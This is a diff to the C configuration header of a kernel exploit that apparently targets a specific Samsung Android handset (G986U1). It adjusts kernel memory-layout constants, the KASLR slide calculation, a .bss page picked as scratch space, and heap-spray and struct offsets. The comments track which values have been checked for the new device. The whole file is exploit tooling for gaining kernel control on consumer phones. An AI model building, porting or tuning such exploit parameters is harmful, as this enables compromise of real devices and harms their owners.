@@ -34,8 +34,8 @@
 #define P0_PAGE_OFFSET 0xffffffc000000000ULL             /* [A] candidate VA39 PAGE_OFFSET from config */
 #define P0_PHYS_OFFSET 0x80000000ULL                     /* UNVERIFIED for this handset */
 #define P0_KERNEL_PHYS_LOAD 0xA0001000ULL              /* UNVERIFIED: inherited G988U value; must be measured for G986U1 */
-#define KERNELSNITCH_IDENTITY_START 0xffffff8000000000ULL
-#define KERNELSNITCH_IDENTITY_END 0xffffffc000000000ULL /* candidate VA39 span */
+#define KERNELSNITCH_IDENTITY_START P0_PAGE_OFFSET       /* VA39 linear map; mm_struct candidates live here */
+#define KERNELSNITCH_IDENTITY_END 0xffffffc400000000ULL /* 16GB upper bound, runtime-clamped from MemTotal */
 #define DIRECT_MAP_BASE 0xffffffc000000000ULL           /* candidate linear-map base */
 #define DIRECT_MAP_END 0xffffffc400000000ULL            /* candidate 16GB window */
 #define VMEMMAP_START 0xffffffbf00000000ULL             /* candidate VA39 vmemmap */
@@ -124,13 +124,14 @@
 #define SLIDE_SYSCTL_BOOTID_IMAGE (KIMAGE_TEXT_BASE + SLIDE_SYSCTL_BOOTID_OFF)
 
 /* ---------------- slide mirror scratch ----------------
- * Inherited reference offset only. The candidate falls inside CHYC1 .bss,
- * but this image has not been checked for references or safe runtime use.
+ * Static image check: this page is inside CHYC1 .bss and has no kallsyms
+ * symbol, ADR/ADRP code reference, or .rela.dyn relocation. It should be
+ * zeroed by normal .bss init, but it has not been probed on a live device.
  */
 #define SLIDE_MIRROR_MODE 1
-#define SLIDE_MIRROR_LOCK_OFF 0x04070000ULL            /* UNVERIFIED G986U1 .bss scratch candidate; no live probe */
+#define SLIDE_MIRROR_LOCK_OFF 0x04070000ULL            /* [A] unused CHYC1 .bss page; runtime state unverified */
 #define SLIDE_MIRROR_LOCK_IMAGE (KIMAGE_TEXT_BASE + SLIDE_MIRROR_LOCK_OFF)
-#define SLIDE_MIRROR_LOCK SLIDE_MIRROR_LOCK_IMAGE      /* UNVERIFIED runtime alias */
+#define SLIDE_MIRROR_LOCK SLIDE_MIRROR_LOCK_IMAGE      /* link VA + per-boot KASLR slide */
 
 /* ---------------- exploit-internal spray layout (target-independent) ---------------- */
 #define LOCK_OFF 0x1350
@@ -256,3 +257,4 @@
 #define FOPS_SHOW_FDINFO_OFF 0xd8
 
 #endif
+
